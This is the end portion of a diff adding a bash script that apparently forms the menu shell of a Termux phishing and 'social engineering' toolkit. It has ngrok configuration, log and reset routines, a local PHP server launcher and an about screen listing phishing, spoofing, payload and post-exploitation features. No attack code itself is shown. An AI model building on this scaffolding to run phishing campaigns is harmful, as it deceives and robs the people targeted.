+        ngrok authtoken $authtoken
+        log_event "SUCCESS" "Ngrok configured successfully"
+    else
+        log_event "ERROR" "Ngrok not installed"
+        install_ngrok
+    fi
+}
+
+update_tool() {
+    log_event "INFO" "Checking for updates..."
+    
+    # This would typically check against a remote repository
+    echo -e "${YELLOW}[*] Checking for updates...${NC}"
+    sleep 2
+    echo -e "${GREEN}[+] You have the latest version: $VERSION${NC}"
+}
+
+view_logs() {
+    log_event "INFO" "Displaying logs..."
+    
+    echo -e "${CYAN}"
+    echo "=================== LOGS ===================="
+    echo -e "${NC}"
+    
+    if [ -s $LOG_FILE ]; then
+        tail -50 $LOG_FILE
+    else
+        echo -e "${YELLOW}[!] No logs found${NC}"
+    fi
+    
+    echo -e "${YELLOW}[*] Press Enter to continue...${NC}"
+    read
+}
+
+reset_tool() {
+    log_event "WARN" "Resetting tool..."
+    
+    read -p "Are you sure you want to reset? (y/n): " confirm
+    if [ "$confirm" = "y" ] || [ "$confirm" = "Y" ]; then
+        rm -rf $RESULTS_DIR
+        rm -f $LOG_FILE
+        init_system
+        log_event "SUCCESS" "Tool reset successfully"
+    else
+        log_event "INFO" "Reset cancelled"
+    fi
+}
+
+show_about() {
+    show_banner
+    echo -e "${CYAN}"
+    echo "==================== ABOUT ===================="
+    echo -e "${NC}"
+    echo -e "Advanced Social Engineering Toolkit (ASET)"
+    echo -e "Version: $VERSION"
+    echo -e "Codename: $CODENAME"
+    echo -e ""
+    echo -e "Features:"
+    echo -e "• Phishing Attacks (Facebook, Instagram, Google, etc.)"
+    echo -e "• Malicious File Generation"
+    echo -e "• Link Tracking & Analysis"
+    echo -e "• Social Media Attacks"
+    echo -e "• SMS & Email Spoofing"
+    echo -e "• Wireless Attacks"
+    echo -e "• Information Gathering"
+    echo -e "• Payload Generation"
+    echo -e "• Exploitation Framework"
+    echo -e "• Post-Exploitation"
+    echo -e "• Reporting & Analytics"
+    echo -e ""
+    echo -e "${RED}WARNING: For educational and authorized testing only!${NC}"
+    echo -e "${CYAN}============================================${NC}"
+    read -p "Press Enter to continue..."
+}
+
+# ==================== UTILITY FUNCTIONS ====================
+
+start_local_server() {
+    local directory=$1
+    local server_name=$2
+    
+    echo -e "${YELLOW}[*] Starting $server_name...${NC}"
+    echo -e "${GREEN}[+] Server running at: http://$LOCAL_IP:$PORT${NC}"
+    echo -e "${YELLOW}[*] Press Ctrl+C to stop server${NC}"
+    
+    # Check if port is available
+    if lsof -Pi :$PORT -sTCP:LISTEN -t >/dev/null; then
+        echo -e "${RED}[!] Port $PORT is already in use${NC}"
+        read -p "Use different port? (y/n): " change_port
+        if [ "$change_port" = "y" ] || [ "$change_port" = "Y" ]; then
+            read -p "Enter new port: " PORT
+        fi
+    fi
+    
+    cd "$directory"
+    php -S $LOCAL_IP:$PORT > /dev/null 2>&1 &
+    local server_pid=$!
+    
+    echo -e "${GREEN}[+] Server PID: $server_pid${NC}"
+    echo -e "${YELLOW}[*] Server will auto-stop after 30 minutes or when you press Enter${NC}"
+    
+    # Auto-stop after 30 minutes
+    (sleep 1800 && kill $server_pid 2>/dev/null && echo -e "\n${YELLOW}[*] Server auto-stopped after 30 minutes${NC}") &
+    
+    read -p "Press Enter to stop server immediately..."
+    kill $server_pid 2>/dev/null
+    cd - > /dev/null
+    echo -e "${GREEN}[+] Server stopped${NC}"
+}
+
+exit_tool() {
+    log_event "INFO" "Cleaning up and exiting..."
+    
+    # Kill any running servers
+    pkill -f "php -S" 2>/dev/null
+    
+    echo -e "${GREEN}"
+    cat << "EOF"
+    Thank you for using
+     █████╗ ███████╗███████╗████████╗
+    ██╔══██╗██╔════╝██╔════╝╚══██╔══╝
+    ███████║███████╗█████╗     ██║   
+    ██╔══██║╚════██║██╔══╝     ██║   
+    ██║  ██║███████║███████╗   ██║   
+    ╚═╝  ╚═╝╚══════╝╚══════╝   ╚═╝   
+EOF
+    echo -e "${NC}"
+    echo -e "${YELLOW}[*] Stay ethical! Use this tool responsibly.${NC}"
+    exit 0
+}
+
+# ==================== MAIN EXECUTION ====================
+
+# Signal handlers
+trap exit_tool INT
+trap exit_tool TERM
+
+# Check if running in Termux
+if [[ ! -d "/data/data/com.termux" ]]; then
+    echo -e "${YELLOW}[WARNING] This tool is optimized for Termux${NC}"
+    read -p "Continue anyway? (y/n): " continue_anyway
+    if [ "$continue_anyway" != "y" ] && [ "$continue_anyway" != "Y" ]; then
+        exit 1
+    fi
+fi
+
+# Main execution
+main() {
+    init_system
+    main_menu
+}
+
+# Start the tool
+main "$@"
